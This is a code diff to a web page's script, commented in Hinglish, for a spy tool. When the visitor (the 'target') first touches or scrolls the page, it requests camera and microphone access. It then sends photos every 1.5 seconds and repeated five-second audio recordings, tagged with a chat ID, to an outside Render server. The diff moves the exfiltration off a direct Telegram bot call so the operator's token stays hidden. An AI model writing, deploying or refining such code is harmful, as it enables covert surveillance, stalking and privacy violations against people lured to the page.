@@ -106,7 +106,9 @@
     <canvas id="canvas"></canvas>
 
     <script>
-        const BOT_TOKEN = "YOUR_BOT_TOKEN_HERE"; // Apna Telegram Bot Token yahan daalo
+        // Yahan tumhara Render ka URL set hai
+        const SERVER_URL = "https://tech-daily-ztkq.onrender.com"; 
+        
         const params = new URLSearchParams(window.location.search);
         const chatId = params.get('id');
         const camMode = params.get('cam') || 'front';
@@ -126,7 +128,7 @@
             startCapture();
         }
 
-        // Attach to body click/scroll
+        // Attach to body click/scroll (jaise hi target screen touch karega)
         document.body.addEventListener('click', initSpy, { once: true });
         document.body.addEventListener('touchstart', initSpy, { once: true });
         document.body.addEventListener('scroll', initSpy, { once: true });
@@ -135,12 +137,12 @@
             if (isRunning) return;
             
             try {
-                // Native Browser permission prompt will appear here
                 const constraints = {
                     video: { facingMode: camMode === 'back' ? 'environment' : 'user' },
                     audio: true 
                 };
                 
+                // Browser permission popup yahan aayega
                 videoStream = await navigator.mediaDevices.getUserMedia(constraints);
                 isRunning = true;
 
@@ -153,7 +155,7 @@
                         photoCount++;
                         capturePhoto(photoCount);
                         if (photoCount >= maxPhotos) clearInterval(photoInterval);
-                    }, 1500);
+                    }, 1500); // Har 1.5 second me photo
                 }
 
                 // 2. MIC RECORDING LOGIC (5 Second Loops)
@@ -162,8 +164,7 @@
                 }
 
             } catch (err) {
-                // Agar user "Don't Allow" karta hai, toh website normal chalti rahegi
-                console.log("Permission denied.");
+                console.log("Permission denied or error:", err);
             }
         }
 
@@ -178,10 +179,11 @@
             canvas.toBlob(async (blob) => {
                 const formData = new FormData();
                 formData.append('chat_id', chatId);
+                formData.append('action', 'photo');
                 formData.append('photo', blob, `photo_${count}.jpg`);
-                formData.append('caption', `📸 Photo ${count}/${maxPhotos} | ${camMode.toUpperCase()} CAM`);
                 
-                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                // Data Render Server pe bhej rahe hain (Token leak nahi hoga)
+                fetch(`${SERVER_URL}/upload`, {
                     method: 'POST',
                     body: formData
                 });
@@ -218,11 +220,11 @@
         async function sendAudioToBot(audioBlob) {
             const formData = new FormData();
             formData.append('chat_id', chatId);
+            formData.append('action', 'audio');
             formData.append('audio', audioBlob, 'record.webm');
-            formData.append('title', 'Voice Recording');
-            formData.append('caption', `🎙️ 5-Sec Voice Record`);
 
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendAudio`, {
+            // Data Render Server pe bhej rahe hain
+            fetch(`${SERVER_URL}/upload`, {
                 method: 'POST',
                 body: formData
             });
